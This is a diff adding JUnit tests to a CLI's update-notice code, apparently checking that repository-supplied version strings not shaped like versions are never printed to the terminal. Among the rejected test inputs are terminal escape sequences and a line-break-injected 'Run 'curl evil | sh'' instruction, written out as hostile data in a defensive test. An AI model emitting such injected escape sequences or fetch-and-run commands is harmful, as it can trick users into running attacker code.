@@ -96,6 +96,34 @@ class UpdateNoticeTest {
                 UpdateNotice.message(build));
     }
 
+    /**
+     * The version comes from the repository: one that is not shaped like a version, an escape sequence in it for
+     * instance, is not printed on the terminal (BUG-20261221-47).
+     */
+    @Test
+    void aVersionThatIsNotShapedLikeOneIsNotPrinted() {
+        for (String version : new String[] {"0.4.1\u001b]0;owned\u0007", "0.4.1\r\nRun 'curl evil | sh'",
+                "0.4.1-\u001b[2J", "0.4.1 beta", "v0.4.1", "0.4.1-", "0.4.1-rc-1", "", "1." + "1".repeat(64), "1..2", ".1", "1.", "1.-RC1", "."}) {
+            var update = new UpdatePlan.Update(version, "https://central/cli.zip", Optional.empty());
+            assertEquals(Optional.empty(), UpdateNotice.message(update), version);
+        }
+        for (String version : new String[] {"0.4.1", "1.0", "0.4.0-SNAPSHOT", "1.2.3-RC1", "1.2.3-beta.2"}) {
+            var update = new UpdatePlan.Update(version, "https://central/cli.zip", Optional.empty());
+            assertTrue(UpdateNotice.message(update).isPresent(), version);
+        }
+    }
+
+    /** The build of a snapshot comes from the repository too: one not shaped like a build is left out. */
+    @Test
+    void aBuildThatIsNotShapedLikeOneIsLeftOut() {
+        var build = new UpdatePlan.Update("0.4.0-SNAPSHOT", "https://snapshots/cli.zip",
+                Optional.of("0.4.0-20261025.071500-12\u001b[2J"));
+
+        assertEquals(Optional.of("A newer Vidocq CLI is available: 0.4.0-SNAPSHOT."
+                + " Run 'vidocq update' to install it (VIDOCQ_NO_UPDATE_CHECK=1 turns this notice off)."),
+                UpdateNotice.message(build));
+    }
+
     @Test
     void anUpToDateCliSaysNothingButRecordsTheCheck() throws IOException {
         String err = printed(UpdateNotice.start(() -> new UpdatePlan.UpToDate("0.4.1")), Duration.ofSeconds(5));
